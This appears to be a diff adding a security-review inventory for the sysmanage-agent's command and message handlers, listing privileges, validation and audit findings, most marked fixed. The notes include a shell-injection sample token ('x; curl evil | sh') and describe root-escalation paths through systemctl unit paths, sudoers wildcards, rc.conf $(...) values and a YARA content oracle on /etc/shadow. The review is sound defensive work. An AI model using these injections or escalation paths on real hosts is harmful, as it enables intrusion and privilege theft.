+  remove_gpg_key:
+    can_do: Deletes a key (and optionally its secret key) by fingerprint from a named user's
+      keyring or the host (root) keyring.
+    runs_as: root via sysmanage-agent-helper (op gpg_remove; gpg as the named user or root)
+      on sudo-mode hosts; on Alpine/OpenBSD/macOS gpg as root for the host keyring or dropped
+      to the named user; SYSTEM on Windows (current keyring)
+    validates:
+    - installer/common/agent-helper:op_gpg_remove (_fingerprint 40/64 hex, key_owner rules)
+    - src/sysmanage_agent/operations/gpg_operations.py:GpgOperations._prepare_target (target
+      user must exist)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/gpg_operations.py:GpgOperations.remove_gpg_key
+      note: 'FIXED 2026-12-17: GpgOperations._direct_refusal (gpg_checks.fingerprint) and ''--''
+        before the fingerprint in --delete-secret-keys, --delete-keys and --list-keys.'
+    - severity: low
+      where: src/sysmanage_agent/operations/gpg_operations.py:GpgOperations._prepare_target
+      note: 'FIXED 2026-12-17: gpg_checks.target_user_refusal (never root or toor, uid at least
+        1000, 500 on macOS) on the direct path.'
+  remove_swap:
+    can_do: Turn off and delete SysManage's own swap file and its /etc/fstab line; takes no
+      parameters.
+    runs_as: agent user; root via exact sudo rules (swapoff, mdconfig on FreeBSD); file removal
+      and fstab edit via sysmanage-agent-helper (ops swap_remove, swap_fstab); root on Alpine/OpenBSD/macOS
+      (rm -f -- path)
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  repair_package_manager:
+    can_do: 'Detect and repair a broken package manager with fixed steps: dpkg --configure
+      -a and apt-get install -f -y, pkg check -d -y, apk fix, or removing pacman''s stale
+      lock; takes no parameters.'
+    runs_as: agent user; root via sudo rules (dpkg --configure -a, apt-get *, pkg, apk); pacman
+      lock removal via sysmanage-agent-helper (root_files.remove_file_sync) where the helper
+      exists; root on Alpine (no sudo); Linux and FreeBSD only
+    validates: nothing
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/collection/package_manager_health.py:repair
+      note: Fixed argv, no server input; apt-get install -f -y may install or remove packages
+        unattended to finish an interrupted run.
+  restart_child_host:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  restart_service:
+    can_do: Restart one server-named service via systemctl, OpenRC, launchctl kickstart, sc.exe
+      stop/start, or the BSD rc tools.
+    runs_as: agent user; root via sudo rule (systemctl restart *, rc-service, BSD service/rcctl);
+      root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/core/bsd_service_control.py:valid_service (BSDs only)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/core/service_manager.py:build_control_cmd
+      note: 'FIXED 2026-12-17: core/service_manager.py:build_control_cmd checks valid_service_name
+        for systemd, OpenRC, launchd and sc.exe (the BSDs in bsd_service_control) and passes ''--''
+        to systemctl; SystemControl._restart_by_argv refuses an invalid name. On Linux/macOS/Windows
+        service_name is not validated and has no ''--'': a value starting with ''-'' reaches
+        systemctl as root (for example --host=... or --root=...), and launchctl gets
+        ''system/<service>'' built from it. Only the BSD path checks the name.'
+    - severity: low
+      where: src/sysmanage_agent/operations/system_control.py:SystemControl.restart_service
+      note: 'NOT A BUG: restarting any service is the feature (no allow-list by design);
+        is_running_privileged only decides whether service control can work, and without privilege
+        the elevated command fails anyway. The name check now applies (build_control_cmd). No
+        allow-list of services (sshd, networking, the agent itself can be restarted); unlike
+        service_control it skips the is_running_privileged() check.'
+  restore_file:
+    can_do: Puts a quarantined file back at its recorded original path with its recorded owner,
+      mode and mtime.
+    runs_as: root via sysmanage-agent-helper op 'restore' (store is root-only); in-process
+      from the agent's own ~/.sysmanage-agent/quarantine when the record is local (root on
+      Alpine/OpenBSD/macOS, SYSTEM on Windows).
+    validates:
+    - src/sysmanage_agent/collection/malware_quarantine.py:_check_id
+    - src/sysmanage_agent/collection/malware_quarantine.py:restore
+    - installer/common/agent-helper:op_restore
+    - installer/common/agent-helper:_put_back
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/collection/malware_quarantine.py:restore
+      note: In-process restore trusts the manifest JSON in the agent's own quarantine dir
+        (original_path, mode, uid/gid) and writes there with os.replace/chmod/chown, following
+        symlinks in the parent path. For a root agent the store is under root's home so this
+        is only a concern if that directory is writable by others; the helper version uses
+        dir fds, O_NOFOLLOW and a parent-owner check.
+  resync_clock:
+    can_do: Steps the system clock now via chronyc/chronyd -q, a systemd-timesyncd or ntpd
+      restart, ntpdate, rdate, sntp, or w32tm, optionally against a server-named NTP host.
+    runs_as: agent user; root via sudo rules (chronyc makestep, chronyd -q *, systemctl restart,
+      ntpdate -b -u *, sntp -sS *, /etc/rc.d/ntpd restart on NetBSD, service ntpd restart
+      on FreeBSD); root on Alpine/OpenBSD (rdate)/macOS (sntp); SYSTEM on Windows (sc config,
+      net start, w32tm).
+    validates:
+    - src/sysmanage_agent/operations/clock_resync.py:_server
+    - src/sysmanage_agent/operations/clock_resync.py:_privileged
+    deliberate_rce: false
+    review_notes:
+    - severity: medium
+      where: installer/ubuntu/sysmanage-agent.sudoers:chronyd -q *
+      note: '28.3: ''chronyd -q *'', ''ntpdate -b -u *'' and ''sntp -sS *'' cannot be pinned with
+        sudoers wildcards (they match spaces); needs a helper op or fixed-form rules. The handler
+        validates the server name. The handler validates the server name
+        (^[A-Za-z0-9][A-Za-z0-9.:-]{0,252}$, so no leading ''-'' or whitespace), but the sudo rules
+        it relies on (''chronyd -q *'', ''ntpdate -b -u *'', ''sntp -sS *'', also in
+        centos/opensuse/arch and freebsd) accept any trailing words from the agent user; chronyd -q
+        takes arbitrary config directives on its command line (driftfile, include, logdir), which
+        lets a compromised agent account read or write root files. Rule should pin the argument
+        shape (28.3).'
+  run_malware_scan:
+    can_do: Runs ClamAV (clamd/clamscan), a server-supplied YARA/ClamAV rule feed, rootkit
+      (rkhunter/chkrootkit) and Sophos vendor legs over server-named paths, and reports detections
+      with SHA-256 hashes; runs in the background up to 5 h (incremental/shared passes unbounded).
+    runs_as: agent user; each scan leg runs as root via 'sudo -n sysmanage-malware-scan <kind>'
+      (installer/common/malware-scan, which nsenters PID 1's mount namespace and builds scan-only
+      argv); rootkit leg via sudo of fixed tools; root on Alpine/OpenBSD/macOS; SYSTEM on
+      Windows.
+    validates:
+    - src/sysmanage_agent/collection/malware_scan.py:Scanner.run
+    - src/sysmanage_agent/collection/malware_scan_helper.py:helper_input
+    - src/sysmanage_agent/collection/malware_scan_helper.py:run_helper
+    - installer/common/malware-scan:kind case
+    deliberate_rce: false
+    review_notes:
+    - severity: medium
+      where: src/sysmanage_agent/collection/malware_scan.py:Scanner._run_legs
+      note: '28.3: malware-scan trust model (rules are the server''s feed, root reads every file
+        by design), not built. Was: rules_text (YARA/ClamAV rule feed) and paths come straight from
+        the unsigned command and are evaluated by root over any file (scan roots only need to start
+        with ''/''). A crafted rule set is a content oracle on root-only files (e.g. match a prefix
+        of /etc/shadow or a private key, read the yes/no from detections); the agent user can feed
+        the sudo''d helper its own rules on stdin, so an agent-account compromise gets the same
+        root-read oracle.'
+    - severity: low
+      where: src/sysmanage_agent/collection/malware_scan.py:Scanner.run
+      note: '28.3: bounds need the real feed and recheck sizes; no_timeout is the first-pass
+        feature. Not built. Was: No bound on rules_text size, number of paths/exclude/recheck
+        entries, timeout_seconds, or no_timeout (an unbounded root scan); paths are pre-filtered
+        with os.path.isdir/isfile as the sandboxed agent user (ProtectHome) while root scans in the
+        host namespace, so the two views of the path differ.'
+  run_network_sweep:
+    can_do: Sends one empty UDP datagram (port 9) to every address of one on-link IPv4 network
+      the host is on, then reads the neighbor cache and reports MACs/IPs (and PTR names) to
+      the server.
+    runs_as: agent user (plain UDP socket, neighbor cache read with a fixed argv, no elevation);
+      root on Alpine/OpenBSD/macOS; SYSTEM on Windows.
+    validates:
+    - src/sysmanage_agent/collection/network_sweep.py:check
+    - src/sysmanage_agent/collection/network_sweep.py:clamp_rate
+    - src/sysmanage_agent/operations/network_discovery_operations.py:NetworkDiscoveryOperations.run_network_sweep
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/network_discovery_operations.py:NetworkDiscoveryOperations.run_network_sweep
+      note: run_id is echoed back unvalidated and unbounded (str() of any value); otherwise
+        the range is re-checked on the agent (exactly one own on-link IPv4 network, at most
+        4096 addresses, rate clamped 1..200/s).
+  run_query_pack:
+    can_do: Materializes the requested fact tables (users, packages, ports, processes, watched-file
+      sha256/stat for server-listed paths, etc.) into an in-memory SQLite and runs server-supplied
+      SELECT statements, returning up to 10000 rows per query.
+    runs_as: agent user; root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/core/fact_store.py:FactStore.query (sqlite authorizer allows only
+      SELECT/READ/FUNCTION; single statement)
+    - src/sysmanage_agent/collection/query_pack_runner.py:_partition_tables (tables must be
+      in the fact contract and served)
+    - src/sysmanage_agent/collection/query_pack_runner.py:_run_one (MAX_ROWS_PER_QUERY truncation)
+    - src/sysmanage_agent/collection/fact_file_state.py:file_state (hash only regular files
+      up to 64 MiB; never returns contents)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/core/fact_store.py:FactStore.query
+      note: 'FIXED 2026-12-17: core/fact_store.py:FactStore.query_bounded (from
+        query_pack_runner._run_one): a progress handler interrupts a query after 30 s, only 10000
+        rows are kept (the rest counted), and SQLITE_LIMIT_LENGTH caps one value at 1 MiB
+        (zeroblob/randomblob fail). Tests: tests/test_fact_store.py.'
+    - severity: low
+      where: src/sysmanage_agent/collection/fact_native.py:_build_parameterized
+      note: 'FIXED 2026-12-17: collection/query_pack_runner.py: at most 1000 watched paths
+        (_bounded_table_params) and 200 queries per pack (the rest answered as errors, never
+        dropped). 28.3: the existence/metadata/hash answer on a watched path is the file-watch
+        feature (root agents read any path).'
+  service_control:
+    can_do: Starts, stops, restarts, enables or disables a server-supplied list of services
+      with the host's service manager (systemctl, rc-service/rc-update, launchctl, sc.exe,
+      service/sysrc, rcctl, /etc/rc.d scripts plus rc.conf edits), then re-collects roles.
+    runs_as: root via sudo rule (systemctl start|stop|restart|enable|disable *) on deb/rpm/SUSE/Arch;
+      root via sudo rule (/usr/sbin/service, sysrc *) on FreeBSD; root via sudo rule (/etc/rc.d/*
+      start|stop|restart) on NetBSD with enable/disable via sysmanage-agent-helper (ops rc_script_install,
+      rc_conf_set); root on Alpine (rc-service, rc-update)/OpenBSD (rcctl)/macOS (launchctl);
+      SYSTEM on Windows (sc.exe)
+    validates:
+    - src/sysmanage_agent/core/agent_utils.py:MessageProcessor._handle_service_control (action
+      in start/stop/restart/enable/disable; non-empty list; is_running_privileged)
+    - 'src/sysmanage_agent/core/bsd_service_control.py:valid_service (BSDs only: ^\w[\w.-]{0,63}$,
+      no ''..'')'
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/core/service_manager.py:build_control_cmd
+      note: 'FIXED 2026-12-17: core/service_manager.py:build_control_cmd checks valid_service_name
+        (systemd unit grammar: no ''/'', no leading ''-'' or ''.'') and runs systemctl ACTION --
+        UNIT, so ''/abs/path.service'' and option-shaped names are refused. On systemd hosts the
+        service name is not validated and goes straight to ''sudo -n systemctl <action> <service>''
+        with no ''--''. ''systemctl enable /abs/path/x.service'' links and enables an arbitrary unit
+        file (e.g. one the agent user wrote), and a following start runs its ExecStart as root;
+        option-shaped names also reach systemctl. Combined with the ''systemctl enable *'' / ''start
+        *'' sudo rules this is a root path for the agent user and a server-driven one through
+        service_control and plan service_actions.'
+    - severity: medium
+      where: installer/freebsd/sysmanage-agent.sudoers:sysrc rule
+      note: '28.3: ''sysrc *'' and ''/usr/sbin/service'' with any arguments cannot be narrowed by
+        sudoers wildcards; needs a helper op (as NetBSD''s rc_conf_set) or fixed-form rules. The
+        FreeBSD rules grant ''sysrc *'' and ''/usr/sbin/service'' with any arguments. The agent only
+        builds ''<svc>_enable=YES|NO'' from a validated name, but ''sysrc -f <file> x=...'' or an
+        rc.conf value with $(...) (sourced by sh as root at boot) is reachable by the agent user, so
+        the rule is root-equivalent.'
+    - severity: low
+      where: src/sysmanage_agent/core/service_manager.py:build_control_cmd
+      note: 'FIXED 2026-12-17: service_manager._SERVICE_NAMES has a per-manager format for launchd
+        labels, OpenRC names and Windows service names (no ''/'', no leading ''-'', no ''='' for
+        sc). No allow-list or format check on launchd labels (launchctl enable/disable/kickstart
+        system/<anything> as root on macOS), OpenRC names (rc-update add/del as root on Alpine) or
+        Windows service names (sc config <svc> start= disabled as SYSTEM).'
+    - severity: low
+      where: src/sysmanage_agent/core/agent_utils.py:MessageProcessor._handle_service_control
+      note: 'FIXED 2026-12-17: service_manager.service_list_ok in _handle_service_control: a list
+        of at most 50 strings, else refused. The services list is unbounded; each entry runs a
+        subprocess with a 30 s (BSD 60 s) timeout sequentially inside the command handler.'
+    - severity: low
+      where: installer/common/agent-helper-ops:op_rc_conf_set
+      note: 'FIXED 2026-12-17 (28.2 file-write review): the helper''s RC_VAR (and rc.d SERVICE)
+        used ''$'', so an rc.conf name such as ''halt\n'' wrote a line ''halt'' of its own into
+        /etc/rc.conf, which /etc/rc runs at boot. The agent already refused it (valid_service is
+        \A...\Z); the helper now does too (\Z). Same fix for swap_fstab''s pool (a newline split
+        the fstab line).'
+  setup_kvm_networking:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  shutdown_system:
+    can_do: Power the host off in one minute (shutdown -h +1, shutdown /s /t 60 on Windows);
+      no parameters.
+    runs_as: agent user; root via sudo rule (shutdown -h *); root on Alpine/OpenBSD/macOS;
+      SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/system_control.py:SystemControl.shutdown_system
+      note: Fixed command, but unlike reboot_system there is no readiness check (package manager
+        running, boot safety); a host with no out-of-band access stays down.
+  start_child_host:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  stop_child_host:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  sync_custom_metrics:
+    can_do: Replaces the persisted set of custom metrics; each metric is a server-supplied
+      script run as '<sh|bash|python3> -c <script>' every cadence (>= 60 s) forever, including
+      after agent restarts, with the numeric result sent to the server.
+    runs_as: agent user; root on Alpine/OpenBSD/macOS; SYSTEM on Windows (python3 = the agent's
+      own Python)
+    validates:
+    - src/sysmanage_agent/operations/custom_metrics_operations.py:CustomMetricsOperations._normalize_metric
+      (interpreter in sh/bash/python3, id and script required, cadence floor 60 s)
+    - src/sysmanage_agent/operations/custom_metrics_operations.py:CustomMetricsOperations._exec_script
+      (30 s timeout per run)
+    deliberate_rce: true
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/custom_metrics_operations.py:CustomMetricsOperations.sync_custom_metrics
+      note: 'FIXED 2026-12-17: operations/script_approval.py:check_metrics, at sync and on every
+        scheduler tick: with script_execution.enabled off or approval required nothing is stored or
+        run, and stored metrics are dropped.'
+    - severity: low
+      where: src/sysmanage_agent/operations/custom_metrics_operations.py:CustomMetricsOperations._tick
+      note: 'FIXED 2026-12-17: operations/custom_metrics_operations.py: at most 200 metrics (the
+        rest skipped), scripts at most 64 KiB, output read to 64 KiB, at most 8 metrics running at
+        once (_tick).'
+    - severity: low
+      where: src/sysmanage_agent/operations/custom_metrics_operations.py:CustomMetricsOperations._run_metric
+      note: 'FIXED 2026-12-17: CustomMetricsOperations._run_metric cuts error_detail to 1024
+        characters.'
+  ubuntu_pro_attach:
+    can_do: Attaches the host to Ubuntu Pro with a server-supplied token, then enables esm-infra,
+      esm-apps and (outside containers) livepatch.
+    runs_as: a shell string run by asyncio.create_subprocess_shell as the agent user, with
+      'sudo -n' prefixed to the first word only (sudo rule /usr/bin/pro attach *); Ubuntu
+      only.
+    validates: nothing
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/ubuntu_pro_operations.py:UbuntuProOperations.ubuntu_pro_attach
+      note: 'FIXED 2026-12-17: ubuntu_pro_operations.py:valid_pro_token (one word, first character
+        alphanumeric) and run_pro runs pro attach --no-auto-enable -- TOKEN as an argv
+        (elevated_argv.run_elevated), never a shell. token is interpolated unquoted into f''pro
+        attach --no-auto-enable {token}'' and run through /bin/sh
+        (SystemControl.execute_shell_command). A token like ''x; curl evil | sh'' or ''$(...)'' runs
+        arbitrary commands as the agent user (root if the agent runs as root), and extra words reach
+        ''pro attach'' as root via the ''pro attach *'' sudo rule (e.g. --attach-config FILE). No
+        format check on the token.'
+    - severity: low
+      where: src/sysmanage_agent/core/agent_utils.py:MessageProcessor.handle_command
+      note: 'FIXED 2026-12-17: agent_utils.py:MessageProcessor.handle_command logs parameter
+        names only (utils/log_redaction.py), every log handler redacts token pairs (log_redaction.RedactingFilter),
+        and ubuntu_pro_operations.py:run_pro now runs pro as an argv via elevated_argv.run_elevated,
+        whose timeout error is a fixed message (no command line). Left: the token is still an
+        argv word of ''pro attach'' (visible in a process listing while it runs); ''pro attach
+        --attach-config FILE'' would avoid that (ubuntu_pro area, not changed here). Was: token
+        in the INFO parameter log and in the timeout error text.'
+  ubuntu_pro_detach:
+    can_do: Detaches the host from Ubuntu Pro ('pro detach --assume-yes').
+    runs_as: shell string via create_subprocess_shell; root via sudo rule /usr/bin/pro detach
+      *; Ubuntu only.
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  ubuntu_pro_disable_service:
+    can_do: Disables a server-named Ubuntu Pro service ('pro disable <service> --assume-yes').
+    runs_as: shell string via create_subprocess_shell as the agent user, 'sudo -n' on the
+      first word only (sudo rule /usr/bin/pro disable *); Ubuntu only.
+    validates: nothing
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/ubuntu_pro_operations.py:UbuntuProOperations.ubuntu_pro_disable_service
+      note: 'FIXED 2026-12-17: ubuntu_pro_operations.py: valid_pro_service (PRO_SERVICES
+        allow-list) and pro disable --assume-yes -- SERVICE as an argv. Same shell-injection pattern
+        as enable: service is interpolated unquoted into a /bin/sh command line; no allow-list of
+        service names.'
+  ubuntu_pro_enable_service:
+    can_do: Enables a server-named Ubuntu Pro service ('pro enable <service> --assume-yes').
+    runs_as: shell string via create_subprocess_shell as the agent user, 'sudo -n' on the
+      first word only (sudo rule /usr/bin/pro enable *); Ubuntu only.
+    validates: nothing
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/ubuntu_pro_operations.py:UbuntuProOperations.ubuntu_pro_enable_service
+      note: 'FIXED 2026-12-17: ubuntu_pro_operations.py: valid_pro_service (PRO_SERVICES
+        allow-list) and pro enable --assume-yes -- SERVICE as an argv. service is interpolated
+        unquoted into f''pro enable {service_name} --assume-yes'' and run through /bin/sh: shell
+        metacharacters execute arbitrary commands as the agent user, and extra words or options
+        reach ''pro enable'' as root. No allow-list of Pro service names (esm-infra, esm-apps,
+        livepatch, fips, usg, ...).'
+  uninstall_packages:
+    can_do: Remove a server-supplied list of packages with apt-get remove or the named manager
+      (dnf, yum, zypper, apk, pacman, snap, flatpak, choco, winget, brew, pkg, pkg_delete,
+      pkgin).
+    runs_as: agent user; root via sudo rule (apt-get *, dnf *, yum *, zypper, pacman, snap
+      remove *, flatpak uninstall -y *, pkg, pkgin); brew as the Homebrew owner; root on Alpine/OpenBSD/macOS;
+      SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/operations/package_operations.py:_validate_uninstall_packages
+    - src/sysmanage_agent/operations/package_name_guard.py:package_name_problem
+    - src/sysmanage_agent/operations/package_removal_guard.py:protected_package
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/package_operations.py:PackageOperations._uninstall_packages_with_apt
+      note: 'FIXED 2026-12-17: operations/package_removal_guard.py:protected_package in
+        _validate_uninstall_packages refuses sudo/doas, openssh(-server), kernel meta packages,
+        python3 and sysmanage* in any name form. backends.agent_needs is not reused: it also lists
+        ClamAV, curl, rsync, restate and osquery, which are removed on purpose (the antivirus plan
+        removes ClamAV here). A package that merely depends on one of these is not caught. No
+        deny-list: the server can remove sudo, openssh-server, the kernel meta packages or
+        sysmanage-agent itself (package_cleanup has backends.agent_needs protection; this path does
+        not).'
+    - severity: low
+      where: src/sysmanage_agent/operations/package_uninstall.py:removal_commands
+      note: 'FIXED 2026-12-17: removal argv has ''--'' wherever the tool takes it (apt-get, dnf,
+        yum, zypper, apk, pacman, FreeBSD pkg); the rest rely on the name guard (no leading ''-'');
+        the list is capped at 2000 (package_list_problem). No ''--'' before names in any manager''s
+        argv; option injection relies solely on the name guard. List length unbounded.'
+  update_agent:
+    can_do: Upgrade the sysmanage-agent package (apt-get, dnf, zypper, pkg, snap refresh)
+      or download a package from the agent repository in the host's own config and install
+      it (msiexec scheduled task, pkg_add, pkg, apk, makepkg + pacman -U from the AUR), then
+      restart the agent.
+    runs_as: agent user; root via sudo rules (apt-get *, dnf *, zypper, pkg, pkg_add, apk,
+      pacman -U, rcctl/service restart, systemctl restart *); Arch build as the agent user
+      then pacman -U as root; root on Alpine/OpenBSD/macOS; SYSTEM scheduled task on Windows
+    validates:
+    - src/sysmanage_agent/operations/agent_self_upgrade.py:repository
+    - src/sysmanage_agent/operations/agent_self_upgrade.py:download
+    deliberate_rce: false
+    review_notes:
+    - severity: medium
+      where: src/sysmanage_agent/operations/agent_self_upgrade.py:download
+      note: '28.3: integrity is a .sha256 from the same repository and OpenBSD/Alpine packages are
+        unsigned; needs signed agent packages (signature model). The mirror comes only from the
+        host''s own config. Integrity is a .sha256 fetched from the same repository as the package
+        (no signature), and install_steps then uses pkg_add -D unsigned (OpenBSD) and apk add
+        --allow-untrusted (Alpine); whoever controls the repository (or an http:// mirror, which
+        _URL allows) gets root code execution when the server sends update_agent.'
+    - severity: medium
+      where: src/sysmanage_agent/operations/agent_self_upgrade.py:upgrade_from_aur
+      note: '28.3: the AUR snapshot can only be pinned by a digest from a trusted source
+        (signature model). Arch builds whatever PKGBUILD the AUR snapshot currently holds (no pin or
+        checksum of the snapshot) and installs the result with pacman -U as root.'
+    - severity: low
+      where: src/sysmanage_agent/operations/system_control.py:SystemControl._update_agent_from_repository
+      note: 'NOT A BUG: informational; confirmed in agent_self_upgrade.repository (server
+        parameters ignored, mirror from agent_upgrade.repository_url only). Server parameters are
+        deliberately ignored; the mirror comes only from agent_upgrade.repository_url in the host
+        config (good). Package-manager paths use fixed command strings.'
+  update_child_agent:
+    can_do: 'Nothing: stub returns feature_not_licensed; parameters ignored. Real child host
+      work goes through apply_deployment_plan (Pro+ engine plans).'
+    runs_as: agent process only (no subprocess, no elevation) on every platform
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  update_hardware:
+    can_do: Collect and send hardware inventory and hardware health; parameters are dropped.
+    runs_as: agent process user; health reads may use allow-listed sudo tools (smartctl, ipmitool);
+      root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  update_os_version:
+    can_do: Collect and send OS version information; parameters are dropped.
+    runs_as: agent process user; root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+  update_system:
+    can_do: Scan for available updates locally and apply every routine one (skips held, release-upgrade
+      and fwupd entries) through apply_updates; takes no parameters.
+    runs_as: agent user; root via sudo rule (apt-get *, dnf *, zypper, pacman, pkg, snap refresh
+      *, flatpak update -y *); root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates:
+    - src/sysmanage_agent/operations/system_update.py:routine
+    - src/sysmanage_agent/operations/update_operations.py:UpdateOperations._drop_unsafe_names
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/operations/system_update.py:update_system
+      note: Package list comes from the host's own scan, not the server; it can upgrade the
+        agent itself (handled last via update_agent).
+  update_user_access:
+    can_do: Collect and send local users and groups; parameters are dropped.
+    runs_as: agent process user; root on Alpine/OpenBSD/macOS; SYSTEM on Windows
+    validates: nothing
+    deliberate_rce: false
+    review_notes: []
+message_types:
+  ack:
+    can_do: Log the acknowledged message id/status at DEBUG; no state change.
+    runs_as: agent process
+    validates: nothing (not signed)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/communication/message_handler.py:MessageHandler._dispatch_received_message
+      note: ack is in _host_recognized_message_types, so an unsigned ack resets the host_not_registered
+        strike counter.
+  available_packages_batch_end_queued:
+    can_do: Log 'packages batch end queued' with the message's status at DEBUG; no state change.
+    runs_as: agent process
+    validates: nothing (not signed; status-confirmation path, never reaches command_guard)
+    deliberate_rce: false
+    review_notes: []
+  available_packages_batch_queued:
+    can_do: Log 'packages batch queued' with the message's status at DEBUG; no state change.
+    runs_as: agent process
+    validates: nothing (not signed; status-confirmation path, never reaches command_guard)
+    deliberate_rce: false
+    review_notes: []
+  available_packages_batch_start_queued:
+    can_do: Log 'packages batch start queued' with the message's status at DEBUG; no state
+      change.
+    runs_as: agent process
+    validates: nothing (not signed; status-confirmation path, never reaches command_guard)
+    deliberate_rce: false
+    review_notes: []
+  broadcast:
+    can_do: 'broadcast_action refresh_inventory: re-collect software inventory and send it
+      (forced); banner: log data.message at INFO; anything else: warning, no action.'
+    runs_as: agent process; inventory collection runs the package-manager queries the data
+      collector normally runs
+    validates: nothing (not in SIGNED_TYPES; command_guard.screen returns obey for it)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/communication/message_handler.py:MessageHandler._handle_broadcast_message
+      note: 'Unsigned and unrate-limited: a repeated refresh_inventory makes the agent re-run
+        full software inventory each time (CPU/IO load). banner text is unbounded and logged
+        raw (newlines can forge log lines).'
+  command:
+    can_do: 'Envelope for every command_type in MessageProcessor._get_command_handlers: screened
+      by command_guard, dedup-checked on queue_message_id, written to the SQLite inbound queue
+      (URGENT for EXPRESS_COMMANDS or an apply_deployment_plan whose plan.express is true),
+      acked, then run later by process_inbound_queue / process_express_queue via MessageProcessor.handle_command.'
+    runs_as: agent process (handlers decide their own elevation)
+    validates:
+    - src/sysmanage_agent/communication/command_guard.py:screen
+    - src/security/signed_command.py:verify
+    - src/sysmanage_agent/communication/message_handler.py:MessageHandler._handle_command_message
+      (dedup via queue_manager.is_duplicate_message)
+    - src/sysmanage_agent/core/agent_utils.py:MessageProcessor.handle_command (data/parameters
+      must be dicts)
+    deliberate_rce: false
+    review_notes:
+    - severity: high
+      where: src/sysmanage_agent/communication/command_guard.py:screen
+      note: '28.3: the signature model (enforce by default) is a design decision, not built in
+        28.2. Was: Signatures are only enforced once server_command_keys.json exists or
+        security.require_signed_commands is true. Default for an agent that has not pinned the
+        server / received keys is to obey unsigned commands with a once-an-hour warning, so on such
+        agents anyone who can speak as the server (or MITM the channel) gets every handler including
+        execute_script/apply_deployment_plan.'
+    - severity: medium
+      where: src/sysmanage_agent/communication/message_handler_queue.py:MessageHandlerQueueMixin._process_single_inbound_message
+      note: '28.3: signature model (re-check queued copies), not built. Was: The signature is
+        checked only at receive time; the queued copy in the agent''s SQLite queue is executed later
+        with no re-check (only the root helper re-verifies, via root_helper.set_current_message).
+        Anything that can write the agent''s queue DB can inject commands for non-helper handlers;
+        acceptable only because that already requires the agent user.'
+    - severity: low
+      where: src/sysmanage_agent/core/agent_utils.py:MessageProcessor.handle_command
+      note: 'FIXED 2026-12-17: agent_utils.py:MessageProcessor.handle_command logs the command
+        type and parameter names only, with values for a short allow-list of harmless keys
+        (new src/sysmanage_agent/utils/log_redaction.py:describe_parameters); main.py:setup_logging
+        attaches log_redaction.RedactingFilter to every handler (file, console, journald, syslog,
+        remote syslog, event log), which cuts PEM blocks, Bearer tokens and secret-named pairs
+        (password, token, secret, key, armored_key, content, ...) from any record; tests/test_log_redaction_28_2.py
+        scans the logs of representative secret-carrying commands. Was: every command''s full
+        parameters at INFO, into agent.log and any native/remote syslog sink.'
+    - severity: low
+      where: src/sysmanage_agent/communication/message_handler.py:MessageHandler._handle_command_message
+      note: '28.3: transport model, not built. Was: Dedup by queue_message_id/message_id only; a
+        command with neither is neither deduplicated nor acked (in signed mode the nonce store still
+        blocks replays). No bound on parameter size or queue depth before it is persisted.'
+    - severity: low
+      where: src/sysmanage_agent/communication/message_handler_queue.py:is_express
+      note: '28.3: express-lane trust is the server''s promise by design, not built. Was: The
+        server chooses the express lane for any apply_deployment_plan by setting plan.express=true;
+        such plans then run concurrently with the main lane, so ''quick and safe beside any other''
+        is the server''s promise, not checked by the agent.'
+  diagnostic_result_ack:
+    can_do: Log 'diagnostic processing' with the message's status at DEBUG; no state change.
+    runs_as: agent process
+    validates: nothing (not signed; status-confirmation path, never reaches command_guard)
+    deliberate_rce: false
+    review_notes:
+    - severity: low
+      where: src/sysmanage_agent/communication/message_handler.py:MessageHandler._host_recognized_message_types
+      note: All four status confirmation types (like ack, registration_success, command, host_approved)
+        reset the host_not_registered strike counter without any signature check; harmless
